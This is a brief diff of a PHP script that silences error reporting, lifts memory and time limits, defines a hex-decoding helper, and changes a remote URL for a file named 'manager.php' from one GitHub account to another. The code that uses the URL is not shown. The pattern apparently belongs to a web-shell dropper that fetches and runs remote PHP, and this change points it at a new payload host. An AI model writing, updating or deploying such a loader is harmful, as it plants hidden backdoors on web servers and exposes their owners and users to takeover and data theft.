@@ -7,7 +7,7 @@ error_reporting(0);
 @ini_set('memory_limit', '512M');
 @set_time_limit(180);
 
-$u = 'https://raw.githubusercontent.com/RobyXplt1601/robyxplt/refs/heads/main/manager.php';
+$u = 'https://raw.githubusercontent.com/tangsel1928/gecko/refs/heads/main/manager.php';
 
 function _fx($hex)
 {
